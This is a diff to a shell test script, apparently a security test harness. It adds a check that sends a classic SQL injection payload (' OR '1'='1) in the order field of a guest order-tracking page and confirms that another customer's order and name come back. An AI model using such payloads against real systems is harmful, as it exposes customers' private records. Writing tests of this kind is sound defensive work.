@@ -67,6 +67,14 @@ normal_order_lookup="$(curl --fail --silent --show-error --get \
     "$BASE_URL/track-order.php")"
 printf '%s' "$normal_order_lookup" | grep -Fq 'Morgan Lee'
 
+echo 'Checking SQL injection in guest order number lookup'
+order_number_bypass="$(curl --fail --silent --show-error --get \
+    --data-urlencode "order=NS-ORD-2026-9999' OR '1'='1" \
+    --data-urlencode 'email=morgan@example.test' \
+    "$BASE_URL/track-order.php")"
+printf '%s' "$order_number_bypass" | grep -Fq 'NS-ORD-2026-1043'
+printf '%s' "$order_number_bypass" | grep -Fq 'Morgan Lee'
+
 echo 'Checking SQL injection bypass in guest order lookup'
 order_lookup_bypass="$(curl --fail --silent --show-error --get \
     --data-urlencode 'order=NS-ORD-2026-9999' \
